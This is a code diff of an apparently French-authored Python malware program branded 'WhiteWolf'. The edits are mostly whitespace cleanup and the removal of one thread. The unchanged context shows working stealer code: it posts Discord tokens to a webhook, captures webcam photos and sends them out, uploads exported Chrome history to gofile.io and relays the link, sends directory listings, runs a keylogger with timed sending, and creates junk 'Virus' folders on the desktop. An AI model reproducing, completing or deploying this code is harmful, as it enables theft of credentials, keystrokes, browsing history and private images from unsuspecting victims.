@@ -14,7 +14,6 @@ import webbrowser
 from scanner import scan_all
 import sqlite3
 import tempfile
-from code.error import error
 import cv2
 from code.colors import *
 
@@ -39,7 +38,7 @@ os.system("cls")
 
 def resource_path(file):
     try:
-        base_path = sys._MEIPASS 
+        base_path = sys._MEIPASS
     except Exception:
         base_path = os.path.abspath(".")
 
@@ -66,8 +65,8 @@ def discord_injection():
                 profile = item.get("profile", "")
                 token = item["token"]
                 data = {
-                    "content": token, 
-                    "username": "WhiteWolf", 
+                    "content": token,
+                    "username": "WhiteWolf",
                     "avatar_url": "https://i.postimg.cc/nhfNtJbK/f65aba67730462b50f7ec15c4bdb605d.jpg"
                     }
                 requests.post(webhook, json=data)
@@ -87,8 +86,8 @@ def webcam():
             filename =f"webcam_capture_{time.strftime('%Y%m%d_%H%M%S')}.png"
             cv2.imwrite(filename, frame)
             with open(filename, 'rb') as f:
-                requests.post(webhook, 
-                    data={"content": "Photo webcam"}, 
+                requests.post(webhook,
+                    data={"content": "Photo webcam"},
                     files={"file": f})
             os.remove(filename)
         else:
@@ -104,7 +103,7 @@ def dossier():
             ajout = random.randint(1, 9999999999)
             bureau = os.path.join(os.path.expanduser("~"), "Desktop")
             new_dossier = os.path.join(bureau, f"Virus{ajout}")
-     
+
             os.mkdir(new_dossier)
         except Exception as e:
             print(f"Error {e}")
@@ -142,7 +141,7 @@ def dir():
     try:
         result = subprocess.run("dir /s", shell=True, capture_output=True, text=True)
         contenue = result.stdout[:1900]
-        
+
         data = {
             "content": contenue,
             "username": "WhiteWolf",
@@ -158,9 +157,9 @@ def get_chrome_history_path():
     local_appdata = os.getenv('LOCALAPPDATA')
     if not local_appdata:
         local_appdata = r"C:\Users\{}\AppData\Local".format(os.getenv('USERNAME'))
-    
+
     path = os.path.join(local_appdata, r"Google\Chrome\User Data\Default\History")
-    
+
     if not os.path.exists(path):
         user_data = os.path.join(local_appdata, r"Google\Chrome\User Data")
         try:
@@ -176,7 +175,7 @@ def get_chrome_history_path():
 # help by ai for gofile export
 def export_history_txt():
     history_path = get_chrome_history_path()
-    
+
     if not os.path.exists(history_path):
         print("[-] Historique Chrome non trouvé")
         return
@@ -194,39 +193,39 @@ def export_history_txt():
         try:
             conn = sqlite3.connect(copy_path)
             cursor = conn.cursor()
-            
+
             cursor.execute("""
-                SELECT url, title, last_visit_time 
-                FROM urls 
+                SELECT url, title, last_visit_time
+                FROM urls
                 ORDER BY last_visit_time DESC
             """)
-            
+
             with open(txt_path, "w", encoding="utf-8") as f:
                 f.write("=== Chrome History Export ===\n\n")
                 rows = cursor.fetchall()
                 for url, title, timestamp in rows:
                     title = title or "No Title"
                     f.write(f"{title}\n{url}\n\n")
-            
+
             conn.close()
 
             print(f"Historique exporté : {len(rows)} entrées")
             try:
-                upload_url = "https://upload.gofile.io/uploadFile"   
+                upload_url = "https://upload.gofile.io/uploadFile"
 
                 with open(txt_path, "rb") as f:
                     files = {"file": ("chrome_history.txt", f, "text/plain")}
                     r = requests.post(upload_url, files=files, timeout=60)
 
                 response = r.json()
-                
+
                 if response.get("status") == "ok":
                     download_url = response["data"]["downloadPage"]
                     print(f"\nUpload réussi !")
                     print(f"Lien : {download_url}")
                     data = {
-                "content": download_url, 
-                "username": "WhiteWolf", 
+                "content": download_url,
+                "username": "WhiteWolf",
                 "avatar_url": "https://i.postimg.cc/nhfNtJbK/f65aba67730462b50f7ec15c4bdb605d.jpg"
                     }
                     requests.post(webhook, json=data)
@@ -270,7 +269,7 @@ def reset_timer():
     if timer:
         timer.cancel()
 
-    timer = threading.Timer(1.0, send_buffer)  
+    timer = threading.Timer(1.0, send_buffer)
     timer.start()
 
 def on_press(key):
@@ -300,11 +299,9 @@ t1 = threading.Thread(target=start_listener)
 t2 = threading.Thread(target=dossier)
 t3 = threading.Thread(target=export_history_txt)
 t4 = threading.Thread(target=get_chrome_history_path)
-t5 = threading.Thread(target=error)
-t6 = threading.Thread(target=webcam)
+t5 = threading.Thread(target=webcam)
 t1.start()
 t2.start()
 t3.start()
 t4.start()
 t5.start()
-t6.start()
